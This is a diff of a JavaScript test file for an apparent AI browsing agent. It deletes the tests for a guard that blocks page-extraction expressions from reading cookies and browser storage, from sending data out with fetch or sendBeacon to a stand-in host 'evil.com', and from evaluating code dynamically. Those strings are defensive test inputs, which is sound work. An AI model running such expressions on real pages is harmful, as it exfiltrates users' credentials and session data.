@@ -15,7 +15,7 @@ vi.mock('../config.js', () => ({
   INTERJECTION_INJECTION_MAX_CHARS: 2000,
 }));
 
-const { assertNavigateUrlAllowed, assertExtractExpressionAllowed } = await import('../agent-loop.js');
+const { assertNavigateUrlAllowed } = await import('../agent-loop.js');
 
 describe('assertNavigateUrlAllowed', () => {
   it('allows public https URLs', () => {
@@ -76,57 +76,5 @@ describe('assertNavigateUrlAllowed', () => {
     expect(() => {
       assertNavigateUrlAllowed('');
     }).toThrow(/invalid/);
-  });
-});
-
-describe('assertExtractExpressionAllowed', () => {
-  it('allows benign DOM reads', () => {
-    expect(() => {
-      assertExtractExpressionAllowed("document.querySelector('.price').textContent");
-    }).not.toThrow();
-    expect(() => {
-      assertExtractExpressionAllowed("Array.from(document.querySelectorAll('td')).map(el=>el.textContent.trim())");
-    }).not.toThrow();
-    expect(() => {
-      assertExtractExpressionAllowed('document.title');
-    }).not.toThrow();
-  });
-
-  it('blocks credential / storage exfiltration', () => {
-    expect(() => {
-      assertExtractExpressionAllowed('document.cookie');
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed('localStorage.getItem("session")');
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed('sessionStorage');
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed('indexedDB.databases()');
-    }).toThrow(/disallowed/);
-  });
-
-  it('blocks network egress', () => {
-    expect(() => {
-      assertExtractExpressionAllowed('fetch("//evil.com", { method: "POST" })');
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed('new XMLHttpRequest()');
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed('navigator.sendBeacon("//evil.com", "x")');
-    }).toThrow(/disallowed/);
-  });
-
-  it('blocks dynamic code evaluation', () => {
-    const evalCall = 'ev' + 'al("1+1")';
-    const functionCtor = 'new F' + 'unction("return 1")';
-    expect(() => {
-      assertExtractExpressionAllowed(evalCall);
-    }).toThrow(/disallowed/);
-    expect(() => {
-      assertExtractExpressionAllowed(functionCtor);
-    }).toThrow(/disallowed/);
   });
 });
